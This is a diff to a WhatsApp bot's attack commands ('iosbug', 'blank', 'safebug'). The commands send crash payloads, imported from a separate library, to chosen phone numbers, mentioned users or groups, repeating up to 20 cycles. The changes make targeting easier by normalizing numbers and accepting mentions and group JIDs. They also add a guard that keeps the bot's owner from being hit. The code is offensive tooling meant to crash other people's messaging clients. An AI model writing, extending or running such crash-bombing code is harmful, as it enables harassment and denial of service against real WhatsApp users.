@@ -11,7 +11,32 @@
 const path = require('path');
 const { jidNormalizedUser, generateWAMessageFromContent } = require('@whiskeysockets/baileys');
 const { blank, IosCrashParsing, iosinVisFC3, crashgrup } = require('../lib/famofc');
+const ownerManager = require('../utils/ownerManager');
 const settings = require('../settings');
+
+function normalizeTargetNumber(rawDigits) {
+    let d = String(rawDigits || '').replace(/[^0-9]/g, '');
+    if (d.startsWith('00')) d = d.slice(2);
+    if (d.startsWith('03') && d.length === 11) d = '92' + d.slice(1);
+    else if (d.startsWith('3') && d.length === 10) d = '92' + d;
+    return d;
+}
+
+async function blockIfProtectedOwner(sock, from, msg, candidates = []) {
+    for (const candidate of candidates) {
+        if (!candidate) continue;
+        if (await ownerManager.isProtectedOwnerTarget(candidate, sock, msg)) {
+            await sock.sendMessage(from, { react: { text: '🚫', key: msg.key } }).catch(() => {});
+            await sock.sendMessage(
+                from,
+                { text: '❌ *Access Denied:* Owner number par bug allowed nahi hai!' },
+                { quoted: msg }
+            );
+            return true;
+        }
+    }
+    return false;
+}
 
 const SAFEBUG_PAYLOAD_PATH = path.join(__dirname, 'safebug.js');
 const NATIVE_FLOW_ADDITIONAL_NODES = [
@@ -113,7 +138,7 @@ async function iosbugCommand(sock, from, msg, isOwner, args = []) {
     }
 
     const parts = args[0].split('|');
-    const targetNumber = parts[0].replace(/[^0-9]/g, '');
+    const targetNumber = normalizeTargetNumber(parts[0]);
     let amount = Math.min(Math.max(parseInt(parts[1]) || 1, 1), 20);
 
     if (!targetNumber) {
@@ -121,6 +146,7 @@ async function iosbugCommand(sock, from, msg, isOwner, args = []) {
     }
 
     const targetJid = targetNumber + '@s.whatsapp.net';
+    if (await blockIfProtectedOwner(sock, from, msg, [targetJid])) return;
     await sock.sendMessage(from, { react: { text: '🍎', key: msg.key } }).catch(() => {});
     await sock.sendMessage(from, { text: `🍎 *Sending iOS Bug to:* +${targetNumber}\n🔄 Cycles: ${amount}\n⏳ Starting...` }, { quoted: msg });
 
@@ -140,7 +166,19 @@ async function blankCommand(sock, from, msg, isOwner, args = []) {
     if (!isOwner) {
         return await sock.sendMessage(from, { text: "❌ *Sirf Bot Owner is command ko use kar sakta hai!*" }, { quoted: msg });
     }
-    const target = args[0] ? args[0].replace(/[^0-9]/g, '') + '@s.whatsapp.net' : from;
+    const mentionedJids = msg?.message?.extendedTextMessage?.contextInfo?.mentionedJid || [];
+    let target = from;
+    if (args[0]) {
+        if (args[0].startsWith('@') && mentionedJids[0]) {
+            target = mentionedJids[0];
+        } else if (args[0].endsWith('@s.whatsapp.net') || args[0].endsWith('@g.us') || args[0].endsWith('@lid')) {
+            target = args[0];
+        } else {
+            const digits = normalizeTargetNumber(args[0]);
+            if (digits.length >= 7) target = `${digits}@s.whatsapp.net`;
+        }
+    }
+    if (await blockIfProtectedOwner(sock, from, msg, [target, ...mentionedJids])) return;
     await sock.sendMessage(from, { react: { text: '💣', key: msg.key } }).catch(() => {});
     try {
         await blank(sock, target);
@@ -171,14 +209,8 @@ async function safebugCommand(sock, from, msg, isOwner, args = []) {
     let targetJid = from;
     let count = 5;
     const firstArg = String(args[0] || '').trim();
-    const mentionedJid = msg?.message?.extendedTextMessage?.contextInfo?.mentionedJid?.[0] || '';
-
-    const normalizeTargetNumber = (rawDigits) => {
-        let d = String(rawDigits || '').replace(/[^0-9]/g, '');
-        if (d.startsWith('00')) d = d.slice(2);
-        if (d.startsWith('03') && d.length === 11) d = '92' + d.slice(1);
-        return d;
-    };
+    const mentionedJids = msg?.message?.extendedTextMessage?.contextInfo?.mentionedJid || [];
+    const mentionedJid = mentionedJids[0] || '';
 
     if (firstArg) {
         if (/^(help|info|usage|\?)$/i.test(firstArg)) {
@@ -228,6 +260,8 @@ async function safebugCommand(sock, from, msg, isOwner, args = []) {
         }
         // Any other non-target text defaults to sending directly in the current chat (`from`)
     }
+
+    if (await blockIfProtectedOwner(sock, from, msg, [targetJid, ...mentionedJids])) return;
 
     const additionalNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
         ? payloadData.additionalNodes
